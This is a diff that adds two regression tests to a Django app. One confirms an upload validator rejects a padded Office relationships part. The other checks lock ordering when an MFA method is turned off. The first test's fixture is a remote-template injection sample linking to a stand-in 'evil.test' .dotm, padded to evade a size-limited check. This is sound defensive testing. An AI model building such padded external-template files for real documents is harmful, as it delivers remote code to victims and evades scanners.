@@ -567,3 +567,51 @@ def test_invitation_for_another_address_cannot_be_accepted_or_resent(db):
         services.resend_invitation(invitation, actor=board)
     with pytest.raises(services.InvitationError):
         services.accept_invitation(invitation, password=PASSWORD)
+
+
+def test_an_office_part_too_large_to_check_is_refused(monkeypatch):
+    """0.157.0 review: padding a relationships part past the size the check
+    reads never lets its outside link through."""
+    from documents import validation
+
+    monkeypatch.setattr(validation, "_MAX_PART", 1000)
+    link = (
+        b'<Relationship Id="r1" Type="http://x/attachedTemplate" '
+        b'Target="https://evil.test/t.dotm" TargetMode="External"/>'
+    )
+    padding = b"<!--" + bytes(33 + n % 90 for n in range(2000)).replace(b"-", b"x") + b"-->"
+    with pytest.raises(validation.UploadRejected, match="too large to check"):
+        validation.check_upload(_docx(rels=padding + link))
+
+
+def test_turning_off_the_app_takes_the_same_lock_as_removing_a_passkey(client, db):
+    """0.157.0 review: at the same moment as a passkey removal, turning off
+    the app must not leave a login with neither."""
+    import time
+
+    from allauth.mfa.models import Authenticator
+    from django.db import connection
+    from django.test.utils import CaptureQueriesContext
+    from django.urls import reverse
+
+    from community.tests.factories import LotFactory, make_member
+
+    user = make_member(lots=[LotFactory()])
+    client.force_login(user)
+    session = client.session
+    session["account_authentication_methods"] = [
+        {"method": "password", "at": time.time(), "reauthenticated": True}
+    ]
+    session.save()
+    url = reverse("mfa_deactivate_totp")
+    app = Authenticator.objects.filter(user=user, type=Authenticator.Type.TOTP)
+    client.post(url)
+    assert app.exists()  # the only method stays
+    Authenticator.objects.create(user=user, type=Authenticator.Type.WEBAUTHN, data={"name": "x"})
+    with CaptureQueriesContext(connection) as queries:
+        client.post(url)
+    assert not app.exists()
+    sql = [q["sql"] for q in queries]
+    lock = next(n for n, q in enumerate(sql) if "FOR UPDATE" in q and "accounts_user" in q)
+    gone = next(n for n, q in enumerate(sql) if q.startswith("DELETE") and "mfa_auth" in q)
+    assert lock < gone
